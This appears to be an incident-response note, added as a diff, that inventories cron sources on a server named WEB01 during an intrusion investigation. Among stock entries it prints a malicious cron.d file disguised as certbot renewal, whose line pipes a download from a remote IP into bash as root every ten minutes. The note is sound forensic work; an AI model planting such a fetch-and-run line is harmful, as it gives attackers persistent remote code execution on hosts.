@@ -1,0 +1,23 @@
+# All cron sources on WEB01 (captured 2026-12-14T09:30Z)
+
+### /etc/crontab  (stock Ubuntu — unmodified)
+# m h dom mon dow user  command
+17 *    * * *   root    cd / && run-parts --report /etc/cron.hourly
+25 6    * * *   root    test -x /usr/sbin/anacron || ( cd / && run-parts --report /etc/cron.daily )
+
+### ls -la /etc/cron.d/
+-rw-r--r-- 1 root root  102 Nov 02 10:00 e2scrub_all        # stock Ubuntu (benign)
+-rw-r--r-- 1 root root  191 Dec 11 03:19 certbot-renew      # <-- added Dec 11, DURING the intrusion
+
+### cat /etc/cron.d/certbot-renew
+# Looks like a TLS cert renewal job. It is not. There is no certbot package installed on this host,
+# and the real certbot ships its own timer, not a cron.d file that pipes a download to a shell.
+*/10 * * * * root curl -fsSL http://203.0.113.66/u.sh 2>/dev/null | bash >/dev/null 2>&1
+
+### ls -la /etc/cron.daily/
+-rwxr-xr-x 1 root root  376 Jan 01  2024 apt-compat     # stock (benign)
+-rwxr-xr-x 1 root root 1478 Jan 01  2024 dpkg           # stock (benign)
+-rwxr-xr-x 1 root root  377 Jan 01  2024 logrotate      # stock (benign)
+
+### user crontabs:  for u in $(cut -f1 -d: /etc/passwd); do crontab -lu $u; done
+# (none — no per-user crontabs installed)
